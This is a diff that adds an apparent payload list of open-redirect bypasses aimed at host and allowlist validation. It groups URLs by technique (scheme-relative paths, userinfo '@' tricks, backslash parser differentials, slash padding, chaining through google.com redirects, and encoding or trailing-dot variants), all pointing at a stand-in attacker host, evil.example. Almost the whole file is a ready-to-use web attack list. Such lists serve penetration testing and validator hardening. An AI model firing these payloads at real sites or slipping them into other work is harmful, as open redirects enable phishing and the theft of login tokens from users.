@@ -1,0 +1,48 @@
+# Host / whitelist validation bypasses for open redirect.
+# Replace evil.example with your controlled host; TRUSTED = the allowlisted host.
+# Confirm the BROWSER navigates off-origin (server-side string checks lie).
+
+# --- network-path reference (scheme-relative: keeps current scheme, goes off-site) ---
+//evil.example
+///evil.example
+////evil.example
+/\/evil.example
+\/\/evil.example
+//evil.example/%2f..
+//evil.example/%2e%2e
+
+# --- userinfo @ trick (browser -> attacker host; substring/startsWith check sees TRUSTED) ---
+https://TRUSTED@evil.example/
+https://TRUSTED.evil.example/
+https://evil.example/TRUSTED
+https://evil.example/?TRUSTED
+https://evil.example/#TRUSTED
+https://evil.example\TRUSTED
+https://evil.example&TRUSTED
+@evil.example
+
+# --- backslash / parser-differential (backend != browser host parsing) ---
+https://TRUSTED\@evil.example
+https://TRUSTED%5C@evil.example
+https://TRUSTED%5B@evil.example
+https://TRUSTED.example%5B@evil.example
+http:\\\\evil.example
+http:\\/\\/evil.example
+
+# --- slash / scheme padding that defeats prefix checks ---
+http:///////evil.example
+https:///////evil.example
+https:/evil.example
+https:/\evil.example
+http:evil.example
+http:@evil.example
+
+# --- allowlisted-open-redirect / trusted-CDN chaining (target accepts only google.com etc.) ---
+https://google.com/amp/s/evil.example
+https://google.com/url?q=https://evil.example
+
+# --- casing / trailing dot / encoding on the trusted host ---
+https://evil.example.
+https://EVIL.EXAMPLE
+https://evil%2eexample
+https://evil．example
